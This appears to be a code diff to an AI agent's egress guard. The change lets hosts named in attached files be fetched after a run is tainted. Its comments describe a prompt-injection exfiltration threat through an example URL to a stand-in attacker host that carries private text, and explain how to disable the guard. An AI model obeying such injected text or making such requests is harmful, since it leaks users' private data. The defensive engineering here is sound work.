@@ -8,9 +8,8 @@ import type { ToolDefinition } from "../tools/define-tool";
  * person's own content (`trust: "user_content"`: the file tools, `run_code`, `knowledge_search`,
  * `past_sessions`), is TAINTED for the rest of that `execute`. From then on `web_fetch` may only open a
  * page on a host the person named in one of their own messages, or one a `web_search` in the same run
- * returned. A host named only inside an attached file never counts: the attachment's author is not the
- * person asking. Any other fetch is answered with a refusal instead of running, so text in a file or a
- * page cannot make the model request `https://attacker.example/?d=<private text>`.
+ * returned. Any other fetch is answered with a refusal instead of running, so text in a file or a page
+ * cannot make the model request `https://attacker.example/?d=<private text>`.
  *
  * Reverse it by passing no guard: `invokeToolGuarded` runs exactly as before without one, so removing
  * the `createEgressGuard` line in each runtime (ai-sdk-runtime.ts, stub-runtime.ts) turns it off.
@@ -169,10 +168,9 @@ function searchResultHosts(output: unknown): string[] {
  * one) the taint is that guard's: a run whose prompt carried private text starts tainted, and a private
  * read adds its output to the material the outbound guard compares queries against.
  *
- * `attachedText` is accepted so the trust decision stays in this guard, but its hosts are never added to
- * `named`. An attachment is third-party content even when the person chose to upload it; once the run is
- * tainted, only the person's typed words or a search result can authorize a host. Before taint every host
- * may already be opened, so this removes no legitimate pre-taint access.
+ * A host named in an attached file (`attachedText`) may be opened too (review, 2026-10-13: a contract that
+ * cites a regulator's site is a page the person wants read). An attachment is not the person's own words, so
+ * a poisoned file can name a host; the outbound guard still refuses an address that carries private text.
  *
  * `tainted` starts the guard in the tainted state. A delegated run (`agents/delegation.ts`) is started by
  * a model, not by the person, from a task the model wrote: it cannot know what the asking run had read,
@@ -185,7 +183,7 @@ export function createEgressGuard(options: {
   outbound?: OutboundGuard;
   tainted?: boolean;
 }): EgressGuard {
-  const named = new Set(options.userText.flatMap(hostsNamedIn));
+  const named = new Set([...options.userText, ...(options.attachedText ?? [])].flatMap(hostsNamedIn));
   const searched = new Set<string>();
   const outbound = options.outbound;
   let readPrivate = options.tainted === true;
